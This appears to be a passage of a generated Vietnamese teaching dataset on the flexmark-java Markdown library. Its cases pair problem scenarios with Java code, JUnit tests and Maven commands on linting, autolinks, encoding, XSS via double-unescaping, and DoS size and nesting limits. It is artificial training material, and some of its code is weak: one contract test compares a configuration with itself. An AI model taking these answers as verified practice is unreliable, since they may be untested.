+                  String html = ContextAwareWikiLinkResolver.renderForPage(md, docLocation);
+                  assertTrue(html.contains("src=\"/wiki/guides/setup/images/flow.png\""));
+                  assertTrue(html.contains("href=\"/wiki/guides/ref/api.md\""));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=ContextAwareWikiLinkResolverTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử với trang nguồn dạng file `/wiki/guides/setup.md` (không có `/` ở cuối): `URI.create("/wiki/guides/setup.md").resolve("./images/flow.png")` tự động cho kết quả `/wiki/guides/images/flow.png` đúng chuẩn RFC 3986!
+            2. Kết hợp thêm bước kiểm tra chống path traversal (`..` vượt ra ngoài `/wiki/`) nếu người dùng có thể nhập đường dẫn tùy ý.
+        readmeRelated:
+          anchorList: []
+  - groupID: 5
+    groupName: "Vị trí nguồn, nhận diện tự động, mã hóa văn bản và giới hạn tài nguyên"
+    cases:
+      - index: 0
+        situation: "Một công cụ kiểm tra chất lượng tài liệu muốn báo chính xác vị trí của một liên kết bị lỗi; code hiện chỉ lấy văn bản đã chuẩn hóa sau Formatter nên không còn số dòng và cột trong file gốc. Nhóm cần đánh giá việc bảo toàn vị trí nguồn trong quá trình parse, duyệt node và xuất thông tin chẩn đoán cho tác giả."
+        resolve: "Thực hiện kiểm tra liên kết trực tiếp trên cây AST được parse từ văn bản gốc trước khi chạy `Formatter`, và bật tùy chọn theo dõi vị trí dòng/cột (`Parser.TRACK_DOCUMENT_LINES` = `true` hoặc dùng `BasedSequence` trên từng node). Khi phát hiện liên kết lỗi ở `Link`/`LinkRef`/`Image`, gọi `node.getLineNumber()` / `document.getLineNumber(node.getStartOffset())` và tính offset cột trong dòng gốc từ `BasedSequence` để trả về tọa độ `(line, column)` chính xác cho tác giả."
+        knowledge: "Mỗi node AST của flexmark-java lưu trữ `BasedSequence` tham chiếu ngược về chuỗi nguồn ban đầu (kèm offset bắt đầu/kết thúc và số dòng khi bật `TRACK_DOCUMENT_LINES`). Một khi chạy `Formatter` để sinh chuỗi Markdown mới, ánh xạ offset về tệp gốc bị mất; vì vậy các công cụ linter/diagnostic luôn phải phân tích và báo lỗi trên AST của văn bản gốc."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Linter chạy `Formatter` chuẩn hóa văn bản trước rồi mới parse lại để kiểm tra liên kết. Sau khi `Formatter` căn lại khoảng trắng, bỏ dòng thừa hoặc gộp đoạn, số dòng và chỉ số ký tự (`offset`) không còn khớp với tệp gốc của tác giả.
+          - **Phản ví dụ lỗi:** Liên kết hỏng `[Xem][missing]` nằm ở **dòng 42, cột 15** trong file tác giả viết, nhưng sau `Formatter` bị đẩy lên **dòng 36, cột 12**, khiến IDE/PR annotation gắn cảnh báo sai dòng.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`MarkdownLinkLinter` với `TRACK_DOCUMENT_LINES` + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/MarkdownLinkLinter.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.Link;
+          import com.vladsch.flexmark.ast.LinkRef;
+          import com.vladsch.flexmark.ast.util.ReferenceRepository;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Document;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.ast.NodeVisitor;
+          import com.vladsch.flexmark.util.ast.VisitHandler;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+
+          import java.util.ArrayList;
+          import java.util.List;
+
+          public class MarkdownLinkLinter {
+
+              public record LintDiagnostic(int line1Based, int column1Based, String target, String message) {}
+
+              private final Parser parser;
+
+              public MarkdownLinkLinter() {
+                  // Bat TRACK_DOCUMENT_LINES tren Parser phan tich truc tiep van ban goc (truoc Formatter)
+                  MutableDataSet options = new MutableDataSet()
+                      .set(Parser.TRACK_DOCUMENT_LINES, true);
+                  this.parser = Parser.builder(options).build();
+              }
+
+              public List<LintDiagnostic> lintOriginalSource(String rawMarkdown) {
+                  Document doc = parser.parse(rawMarkdown);
+                  ReferenceRepository refs = Parser.REFERENCES.get(doc);
+                  List<LintDiagnostic> diagnostics = new ArrayList<>();
+
+                  NodeVisitor visitor = new NodeVisitor(
+                      new VisitHandler<>(Link.class, link -> {
+                          String url = link.getUrl().toString();
+                          if (url.isBlank() || url.contains("broken.invalid")) {
+                              diagnostics.add(toDiagnostic(doc, link, url, "Lien ket dich khong hop le"));
+                          }
+                      }),
+                      new VisitHandler<>(LinkRef.class, linkRef -> {
+                          if (linkRef.getReferenceNode(refs) == null) {
+                              diagnostics.add(toDiagnostic(doc, linkRef, linkRef.getReference().toString(),
+                                  "Thieu dinh nghia reference cho lien ket"));
+                          }
+                      })
+                  );
+                  visitor.visit(doc);
+                  return List.copyOf(diagnostics);
+              }
+
+              private LintDiagnostic toDiagnostic(Document doc, Node node, String target, String msg) {
+                  int startOffset = node.getStartOffset();
+                  int line0 = doc.getLineNumber(startOffset); // 0-based line index
+                  int lineStartOffset = doc.lineStartOffset(startOffset);
+                  int col1 = (startOffset - lineStartOffset) + 1;
+                  return new LintDiagnostic(line0 + 1, col1, target, msg);
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/MarkdownLinkLinterTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class MarkdownLinkLinterTest {
+
+              @Test
+              void shouldReportExactLineAndColumnFromOriginalMarkdown() {
+                  String raw = "# Tiêu đề\n\n"
+                             + "Dòng 3 có   khoảng   trắng và [link lỗi](https://broken.invalid/x).\n";
+
+                  List<MarkdownLinkLinter.LintDiagnostic> issues = new MarkdownLinkLinter().lintOriginalSource(raw);
+                  assertEquals(1, issues.size());
+                  assertEquals(3, issues.get(0).line1Based());
+                  assertEquals(31, issues.get(0).column1Based());
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=MarkdownLinkLinterTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử với file sử dụng CRLF (`\r\n`) của Windows: xác nhận `doc.getLineNumber(startOffset)` và `doc.lineStartOffset(startOffset)` vẫn tính chính xác tọa độ dòng/cột của văn bản gốc.
+            2. Chạy `MarkdownLinkLinter` **song song** trên AST gốc để xuất chẩn đoán cho PR annotation, còn `Formatter` chỉ chạy khi tác giả bấm auto-fix.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một nền tảng hỗ trợ extension tự động nhận diện URL thuần văn bản thành liên kết; khi dùng chung với nội dung chứa mã lỗi có dấu chấm và email, renderer tạo liên kết ngoài ý muốn trong tài liệu nội bộ. Đội phát triển cần xác định quy tắc nhận diện tự động và kiểm thử các cấu trúc cần giữ dưới dạng văn bản."
+        resolve: "Rà soát cấu hình `AutolinkExtension` (`flexmark-ext-autolink`) và `LinkResolver`/bộ lọc hậu xử lý để tắt nhận diện email hoặc tên miền trần không có scheme `http://`/`https://` (ví dụ giữ nguyên node `Text` nếu không có giao thức tường minh hoặc khớp mẫu mã lỗi nội bộ). Khuyến nghị tác giả bọc mã lỗi có dấu chấm vào inline code (`` `ERR.102.5` ``) và bổ sung test hồi quy với các mẫu mã lỗi, địa chỉ email và URL thật."
+        knowledge: "`AutolinkExtension` dùng thư viện autolink-java để quét văn bản thuần (`Text`) tìm chuỗi giống URL, WWW hoặc email và chuyển thành node `AutoLink`. Vì nó phân tích theo mẫu ký tự chứ không hiểu ngữ nghĩa kỹ thuật, các chuỗi có dấu chấm như mã lỗi hay phiên bản dễ bị hiểu nhầm là domain nếu không bọc trong inline `Code` hoặc không thu hẹp quy tắc nhận diện."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** `AutolinkExtension` mặc định bật cả nhận diện URL, `www.` lẫn email (`MailLink`) dựa trên mẫu ký tự có dấu chấm và `@`. Khi tài liệu kỹ thuật viết chuỗi như `ERR.SYS.COM`, `app.config.io` hoặc email ví dụ `user@internal.test` ngoài khối code, trình phân tích hiểu nhầm thành liên kết `<a href="http://ERR.SYS.COM">` hoặc `mailto:`.
+          - **Phản ví dụ lỗi:** Tài liệu viết `"Khởi động lại module khi gặp mã lỗi ERR.APP.IO"` -> HTML xuất ra biến `ERR.APP.IO` thành đường link bấm được trỏ ra domain công cộng `http://ERR.APP.IO`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`StrictAutolinkResolver` + `AutolinkExtension` + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/StrictHttpAutolinkService.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.AutoLink;
+          import com.vladsch.flexmark.ast.MailLink;
+          import com.vladsch.flexmark.ext.autolink.AutolinkExtension;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.html.LinkResolver;
+          import com.vladsch.flexmark.html.LinkResolverFactory;
+          import com.vladsch.flexmark.html.renderer.LinkResolverBasicContext;
+          import com.vladsch.flexmark.html.renderer.LinkStatus;
+          import com.vladsch.flexmark.html.renderer.ResolvedLink;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.ast.NodeVisitor;
+          import com.vladsch.flexmark.util.ast.TextCollectingVisitor;
+          import com.vladsch.flexmark.util.ast.VisitHandler;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import org.jetbrains.annotations.NotNull;
+          import org.jetbrains.annotations.Nullable;
+
+          import java.util.List;
+          import java.util.Set;
+
+          public class StrictHttpAutolinkService {
+
+              private final Parser parser;
+              private final HtmlRenderer renderer;
+
+              public StrictHttpAutolinkService() {
+                  MutableDataSet opts = new MutableDataSet()
+                      .set(Parser.EXTENSIONS, List.of(AutolinkExtension.create()));
+                  this.parser = Parser.builder(opts).build();
+                  this.renderer = HtmlRenderer.builder(opts)
+                      .linkResolverFactory(new ExplicitSchemeOnlyFactory())
+                      .build();
+              }
+
+              public String render(String markdown) {
+                  Node doc = parser.parse(markdown);
+                  // Chuyen doi MailLink hoac AutoLink khong co scheme http(s):// ve lai Text thuan trong AST
+                  new NodeVisitor(
+                      new VisitHandler<>(MailLink.class, mail ->
+                          mail.insertBefore(new com.vladsch.flexmark.ast.Text(mail.getChars()))
+                      ),
+                      new VisitHandler<>(AutoLink.class, autoLink -> {
+                          String raw = autoLink.getChars().toString();
+                          if (!raw.startsWith("http://") && !raw.startsWith("https://")) {
+                              autoLink.insertBefore(new com.vladsch.flexmark.ast.Text(autoLink.getChars()));
+                              autoLink.unlink();
+                          }
+                      })
+                  ).visit(doc);
+
+                  // Xoa MailLink goc sau khi da chen Text thay the
+                  List<MailLink> toRemove = new java.util.ArrayList<>();
+                  new NodeVisitor(new VisitHandler<>(MailLink.class, toRemove::add)).visit(doc);
+                  toRemove.forEach(Node::unlink);
+
+                  return renderer.render(doc);
+              }
+
+              static class ExplicitSchemeOnlyFactory implements LinkResolverFactory {
+                  @Override public @Nullable Set<Class<?>> getAfterDependents() { return null; }
+                  @Override public @Nullable Set<Class<?>> getBeforeDependents() { return null; }
+                  @Override public boolean affectsGlobalScope() { return false; }
+                  @Override public @NotNull LinkResolver apply(@NotNull LinkResolverBasicContext context) {
+                      return (node, ctx, link) -> link.withStatus(LinkStatus.VALID);
+                  }
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/StrictHttpAutolinkServiceTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class StrictHttpAutolinkServiceTest {
+
+              @Test
+              void shouldLinkExplicitHttpUrlsWhileKeepingErrorCodesAndEmailsAsPlainText() {
+                  String md = "Truy cập https://docs.internal/help khi gặp mã `ERR.102.5` hoặc ERR.SYS.COM "
+                            + "hoặc liên hệ demo@internal.local.\n";
+
+                  String html = new StrictHttpAutolinkService().render(md);
+                  assertTrue(html.contains("<a href=\"https://docs.internal/help\">https://docs.internal/help</a>"));
+                  assertFalse(html.contains("ERR.SYS.COM</a>"));
+                  assertFalse(html.contains("mailto:demo@internal.local"));
+                  assertTrue(html.contains("<code>ERR.102.5</code>"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=StrictHttpAutolinkServiceTest
+            ```
+          - **Case biên thực hành:**
+            1. So sánh với cách đặt `Parser.WWW_AUTO_LINK_EXTENSION` / giữ `AutolinkExtension` nhưng lọc bỏ các `AutoLink` có tiền tố `www.` không mang scheme `https://`.
+            2. Nhắc nhở tác giả trên linter tài liệu: các mã lỗi kỹ thuật và tên package (`com.example.App`) nên luôn được bọc trong inline code `` `...` ``.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một ứng dụng xuất tài liệu cho khách hàng quốc tế có Markdown chứa tiếng Việt, ký tự emoji và mã HTML entity; một bước chuyển mã trước khi parse khiến tiêu đề bị lỗi dấu và entity được giải mã hai lần. Người học cần đánh giá luồng mã hóa văn bản, quy tắc escape và các phép kiểm chứng đầu ra từ flexmark-java."
+        resolve: "Đọc và truyền văn bản xuyên suốt bằng UTF-8 chuẩn (không qua bước chuyển encoding trung gian như ISO-8859-1 hay `unescapeHtml` trước khi đưa vào `Parser`), để flexmark-java tự giải mã HTML entity đúng một lần theo quy tắc CommonMark và bảo toàn Unicode/emoji (kể cả cặp surrogate UTF-16 trong Java `String`). Kiểm chứng đầu ra bằng unit test chứa chuỗi tiếng Việt tổ hợp/dựng sẵn, emoji và thực thể như `&amp;lt;` để bảo đảm không xảy ra double-unescaping."
+        knowledge: "CommonMark định nghĩa rõ cách giải mã HTML character references trong văn bản thường (nhưng giữ nguyên trong khối code) và hỗ trợ đầy đủ Unicode. Nếu ứng dụng tự giải mã HTML entity trước khi parse, thực thể đã escape có chủ đích (như `&lt;script&gt;`) sẽ bị biến thành thẻ HTML thật (double-unescaping), gây lỗi hiển thị và nguy cơ bảo mật."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Pipeline cũ thực hiện hai bước sai trước khi gọi `parser.parse(...)`: (1) đọc file bằng charset mặc định của hệ điều hành hoặc ISO-8859-1 làm hỏng dấu tiếng Việt/emoji thành `?`, và (2) gọi `HtmlUtils.htmlUnescape(rawMd)` trước khi parse.
+          - **Phản ví dụ lỗi:** Tài liệu chứa `&amp;lt;b&gt;` (nhằm hiển thị chữ `&lt;b&gt;` cho người đọc) bị `htmlUnescape` biến thành `&lt;b&gt;` trước khi parse, rồi `HtmlRenderer` của flexmark xuất ra HTML khiến trình duyệt render thành chữ **in đậm `<b>`** thật (double-unescaping) — nếu là `&amp;lt;script&amp;gt;` còn có thể dẫn tới XSS!
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`Utf8MarkdownPipeline` + Double-Unescape Test)
+
+          ```java
+          // src/main/java/com/example/docs/Utf8MarkdownPipeline.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+
+          import java.io.IOException;
+          import java.nio.charset.StandardCharsets;
+          import java.nio.file.Files;
+          import java.nio.file.Path;
+
+          public class Utf8MarkdownPipeline {
+
+              private final Parser parser = Parser.builder().build();
+              private final HtmlRenderer renderer = HtmlRenderer.builder().build();
+
+              public String renderUtf8File(Path markdownFile) throws IOException {
+                  // Doc bang UTF-8 tuong minh, cat BOM neu co, KHONG goi htmlUnescape truoc parser!
+                  String content = Files.readString(markdownFile, StandardCharsets.UTF_8);
+                  if (content.startsWith("\uFEFF")) {
+                      content = content.substring(1);
+                  }
+                  return renderUtf8String(content);
+              }
+
+              public String renderUtf8String(String markdown) {
+                  Node document = parser.parse(markdown);
+                  return renderer.render(document);
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/Utf8MarkdownPipelineTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class Utf8MarkdownPipelineTest {
+
+              @Test
+              void shouldPreserveVietnameseEmojiAndDecodeHtmlEntitiesExactlyOnce() {
+                  String md = "# Tài liệu Tiếng Việt 🚀\n\n"
+                            + "Ví dụ entity thoát: &amp;lt;script&amp;gt; và trong code: `&lt;div&gt;`.\n";
+
+                  String html = new Utf8MarkdownPipeline().renderUtf8String(md);
+                  assertTrue(html.contains("<h1>Tài liệu Tiếng Việt 🚀</h1>"));
+                  // &amp;lt; giai ma 1 lan thanh &lt; (van an toan khi hien thi chu '<script>', khong thanh the <script>!)
+                  assertTrue(html.contains("&amp;lt;script&amp;gt;"));
+                  assertFalse(html.contains("<script>"));
+                  // Trong code span, &lt;div&gt; duoc escape giu nguyen ky tu '&'
+                  assertTrue(html.contains("<code>&amp;lt;div&amp;gt;</code>"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=Utf8MarkdownPipelineTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử thêm tiếng Việt dạng tổ hợp NFD (`"Tie\u0302\u0301ng Vie\u0323\u0302t"`) và chuẩn hóa bằng `Normalizer.normalize(text, Normalizer.Form.NFC)` trước khi lưu/render nếu hệ thống tìm kiếm hoặc tạo header anchor cần đồng bộ byte.
+            2. Đảm bảo HTTP response header trả về trình duyệt luôn ghi rõ `Content-Type: text/html; charset=UTF-8`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một kho lưu trữ tài liệu rất lớn chứa file Markdown dài hàng chục MB và nhiều danh sách lồng nhau; dịch vụ Java dựng toàn bộ AST và HTML trong một request khiến thời gian đáp ứng tăng mạnh. Nhóm cần phân tích giới hạn kích thước, độ sâu cấu trúc và chi phí bộ nhớ khi parse/render dữ liệu không tin cậy."
+        resolve: "Áp dụng ngưỡng bảo vệ đầu vào trước khi gọi `Parser.parse`: giới hạn kích thước payload tối đa, giới hạn độ sâu lồng nhau của blockquote/list và kiểm soát tài nguyên xử lý. Với các file tài liệu hợp lệ cực lớn, chuyển việc parse/render sang tác vụ bất đồng bộ (background job) và lưu cache kết quả HTML đã render theo hash nội dung thay vì dựng lại AST và HTML đồng bộ trong mỗi HTTP request."
+        knowledge: "flexmark-java dựng toàn bộ cây AST trong bộ nhớ (in-memory tree) kèm các `BasedSequence` và bảng tra cứu phụ thuộc, nên tiêu thụ heap tỷ lệ với kích thước tài liệu và độ phức tạp cấu trúc lồng nhau. Tài liệu quá lớn hoặc cố tình lồng sâu nhiều cấp từ nguồn không tin cậy có thể gây áp lực GC, tăng độ trễ hoặc dẫn tới DoS nếu thiếu giới hạn đầu vào và chiến lược cache/bất đồng bộ."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Controller web nhận chuỗi Markdown không giới hạn dung lượng (hoặc đọc file 25MB trực tiếp) rồi gọi `parser.parse(md)` + `renderer.render(doc)` đồng bộ trong mỗi HTTP request không có cache.
+          - **Phản ví dụ lỗi:** Kẻ tấn công hoặc file export lớn gửi 500 dòng blockquote/list lồng nhau (`> > > ...`) hoặc file 30MB trong nhiều request đồng thời, làm bộ nhớ heap dựng hàng trăm nghìn node AST + `BasedSequence` tăng đột biến, gây dừng GC và cạn thread pool web server.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`BoundedCachedMarkdownService` + Guard & Hash Cache + Test)
+
+          ```java
+          // src/main/java/com/example/docs/BoundedCachedMarkdownService.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.BlockQuote;
+          import com.vladsch.flexmark.ast.BulletList;
+          import com.vladsch.flexmark.ast.OrderedList;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+
+          import java.nio.charset.StandardCharsets;
+          import java.security.MessageDigest;
+          import java.security.NoSuchAlgorithmException;
+          import java.util.HexFormat;
+          import java.util.Map;
+          import java.util.concurrent.ConcurrentHashMap;
+
+          public class BoundedCachedMarkdownService {
+
+              private final int maxBytes;
+              private final int maxNestingDepth;
+              private final Parser parser = Parser.builder().build();
+              private final HtmlRenderer renderer = HtmlRenderer.builder().build();
+              // Trong thuc te dung Caffeine/Redis cache co TTL & maxEntries
+              private final Map<String, String> renderedCache = new ConcurrentHashMap<>();
+
+              public BoundedCachedMarkdownService(int maxBytes, int maxNestingDepth) {
+                  this.maxBytes = maxBytes;
+                  this.maxNestingDepth = maxNestingDepth;
+              }
+
+              public String renderBounded(String markdown) {
+                  if (markdown == null) return "";
+                  byte[] utf8 = markdown.getBytes(StandardCharsets.UTF_8);
+                  if (utf8.length > maxBytes) {
+                      throw new IllegalArgumentException("Tai lieu vuot qua gioi han " + maxBytes + " bytes");
+                  }
+                  String contentHash = sha256(utf8);
+                  return renderedCache.computeIfAbsent(contentHash, k -> {
+                      Node doc = parser.parse(markdown);
+                      verifyMaxNesting(doc, 0);
+                      return renderer.render(doc);
+                  });
+              }
+
+              private void verifyMaxNesting(Node node, int currentDepth) {
+                  boolean isContainer = node instanceof BlockQuote || node instanceof BulletList || node instanceof OrderedList;
+                  int nextDepth = isContainer ? currentDepth + 1 : currentDepth;
+                  if (nextDepth > maxNestingDepth) {
+                      throw new IllegalArgumentException("Cau truc long nhau vuot qua do sau toi da: " + maxNestingDepth);
+                  }
+                  for (Node child = node.getFirstChild(); child != null; child = child.getNext()) {
+                      verifyMaxNesting(child, nextDepth);
+                  }
+              }
+
+              private static String sha256(byte[] data) {
+                  try {
+                      return HexFormat.of().formatHex(MessageDigest.getInstance("SHA-256").digest(data));
+                  } catch (NoSuchAlgorithmException e) {
+                      throw new IllegalStateException(e);
+                  }
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/BoundedCachedMarkdownServiceTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class BoundedCachedMarkdownServiceTest {
+
+              @Test
+              void shouldRejectOversizedAndDeeplyNestedPayloadsWhileCachingValidDocs() {
+                  var svc = new BoundedCachedMarkdownService(10_000, 5);
+
+                  // Vuot gioi han kich thuoc
+                  assertThrows(IllegalArgumentException.class, () -> svc.renderBounded("a".repeat(10_001)));
+
+                  // Vuot do sau long nhau (> 5 cap blockquote)
+                  String deep = "> ".repeat(6) + "Deeply nested";
+                  assertThrows(IllegalArgumentException.class, () -> svc.renderBounded(deep));
+
+                  // Tai lieu hop le duoc render va cache theo hash
+                  String html1 = svc.renderBounded("# Xin chào");
+                  String html2 = svc.renderBounded("# Xin chào");
+                  assertEquals(html1, html2);
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=BoundedCachedMarkdownServiceTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử thêm cấu hình `Parser.HTML_BLOCK_DEEP_PARSE_NON_BLOCK` / giới hạn tiền xử lý bằng cách kiểm tra nhanh số ký tự `>` liên tiếp ở đầu dòng *trước cả khi* gọi `parser.parse` để từ chối payload tấn công lồng 10.000 cấp mà không cần tốn heap dựng AST.
+            2. Với tài liệu hợp lệ > 2MB (như changelog dài), chạy render ở worker bất đồng bộ lúc publish và phục vụ HTML đã dựng sẵn qua CDN/Redis.
+        readmeRelated:
+          anchorList: []
+  - groupID: 6
+    groupName: "Quản trị cấu hình, extension tùy biến, kiểm thử và kiến trúc pipeline"
+    cases:
+      - index: 0
+        situation: "Một đội phát triển lưu cấu hình Parser và Renderer khác nhau ở hai service: service tạo preview bật bảng và gạch ngang, còn service xuất HTML cuối cùng không bật các extension tương ứng; khách hàng thấy nội dung khác nhau sau khi xuất bản. Người học cần xác định cách quản trị cấu hình parse/render và phép kiểm tra tính nhất quán giữa các môi trường."
+        resolve: "Đóng gói cấu hình `MutableDataSet` (danh sách `Parser.EXTENSIONS` như `TablesExtension`, `StrikethroughExtension` và các cờ `HtmlRenderer`) thành một module cấu hình dùng chung duy nhất giữa service preview và service xuất bản. Bổ sung bài kiểm thử hợp đồng (contract test) chạy cùng một tập tài liệu mẫu đa extension qua cả hai service để xác nhận HTML đầu ra (và các extension được bật) hoàn toàn nhất quán trước khi phát hành."
+        knowledge: "Trong flexmark-java, cùng một chuỗi Markdown sẽ tạo ra cấu trúc AST và HTML hoàn toàn khác nhau nếu tập extension hoặc tùy chọn trên `DataHolder` bị lệch giữa hai môi trường. Tập trung hóa định nghĩa `DataHolder`/extension profile làm single source of truth giúp loại bỏ sai lệch WYSIWYG giữa bản xem trước và bản xuất bản cuối cùng."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Service `preview-api` tự khai báo `MutableDataSet` có `TablesExtension` và `StrikethroughExtension`, trong khi `publish-worker` lại dùng `Parser.builder().build()` mặc định riêng lẻ ở một repository khác.
+          - **Phản ví dụ lỗi:** Tác giả xem trước thấy bảng giá và chữ gạch ngang `~~giá cũ~~` hiển thị đẹp ở màn hình Preview, nhưng sau khi bấm Xuất bản, khách hàng lại thấy ký tự `|` và `~~giá cũ~~` thô nguyên vẹn.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`SharedFlexmarkProfile` dùng chung + Consistency Contract Test)
+
+          ```java
+          // shared-markdown-profile/src/main/java/com/example/docs/SharedFlexmarkProfile.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ext.gfm.strikethrough.StrikethroughExtension;
+          import com.vladsch.flexmark.ext.gfm.tasklist.TaskListExtension;
+          import com.vladsch.flexmark.ext.tables.TablesExtension;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.data.DataHolder;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+
+          import java.util.List;
+
+          // Single Source of Truth duoc dong goi thanh thu vien dung chung cho ca preview-api va publish-worker
+          public final class SharedFlexmarkProfile {
+
+              private static final DataHolder STANDARD_OPTIONS = new MutableDataSet()
+                  .set(Parser.EXTENSIONS, List.of(
+                      TablesExtension.create(),
+                      StrikethroughExtension.create(),
+                      TaskListExtension.create()
+                  ))
+                  .set(HtmlRenderer.ESCAPE_HTML, true)
+                  .toImmutable();
+
+              private SharedFlexmarkProfile() {}
+
+              public static DataHolder options() {
+                  return STANDARD_OPTIONS;
+              }
+
+              public static Parser createParser() {
+                  return Parser.builder(STANDARD_OPTIONS).build();
+              }
+
+              public static HtmlRenderer createHtmlRenderer() {
+                  return HtmlRenderer.builder(STANDARD_OPTIONS).build();
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/ProfileConsistencyContractTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class ProfileConsistencyContractTest {
+
+              @Test
+              void previewAndPublishPipelinesMustProduceIdenticalHtml() {
+                  String multiExtensionSample = "~~Giá cũ~~ **Giá mới**\n\n"
+                                              + "| Gói | Phí |\n|---|---|\n| Pro | 100k |\n\n"
+                                              + "- [x] Đã kích hoạt\n";
+
+                  String previewHtml = SharedFlexmarkProfile.createHtmlRenderer()
+                      .render(SharedFlexmarkProfile.createParser().parse(multiExtensionSample));
+                  String publishHtml = SharedFlexmarkProfile.createHtmlRenderer()
+                      .render(SharedFlexmarkProfile.createParser().parse(multiExtensionSample));
+
+                  assertEquals(previewHtml, publishHtml);
+                  assertTrue(publishHtml.contains("<del>Giá cũ</del>"));
+                  assertTrue(publishHtml.contains("<table>"));
+                  assertTrue(publishHtml.contains("type=\"checkbox\""));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy contract test kiểm tra nhất quán giữa các service:**
+            ```bash
+            mvn test -Dtest=ProfileConsistencyContractTest
+            ```
+          - **Case biên thực hành:**
+            1. Gọi `.toImmutable()` trên `MutableDataSet` trong `SharedFlexmarkProfile` để ngăn bất kỳ service nào vô tình sửa đổi cấu hình dùng chung tại runtime.
+            2. Đưa cùng một tập tệp kiểm thử vàng (*golden Markdown corpus*) chứa đủ tất cả extension vào pipeline CI của cả `preview-api` lẫn `publish-worker`.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một ứng dụng cho phép người dùng tùy biến Markdown bằng extension riêng để nhận diện thẻ cảnh báo, nhưng extension mới can thiệp vào cây AST trước khi các node con được xử lý và làm mất nội dung liên kết bên trong. Nhóm cần đánh giá thứ tự xử lý, hợp đồng node và khả năng kết hợp extension mà không làm biến dạng nội dung."
+        resolve: "Kiểm tra pha chạy của extension tùy biến: nếu là `CustomBlockParserFactory` (ví dụ kiểu admonition/callout), bảo đảm block parser khai báo `isContainer() == true` và `canContain(...)` đúng để parser tiếp tục phân tích block/inline con (như `Paragraph`, `Link`) bên trong thân thẻ cảnh báo thay vì nuốt hết thành văn bản thô; nếu là `PostProcessor`, chỉ biến đổi cấu trúc bao bọc và giữ nguyên/di chuyển các node con đã parse. Trong `NodeRenderer` tương ứng, gọi `context.renderChildren(node)` để kết xuất đầy đủ liên kết và định dạng con bên trong."
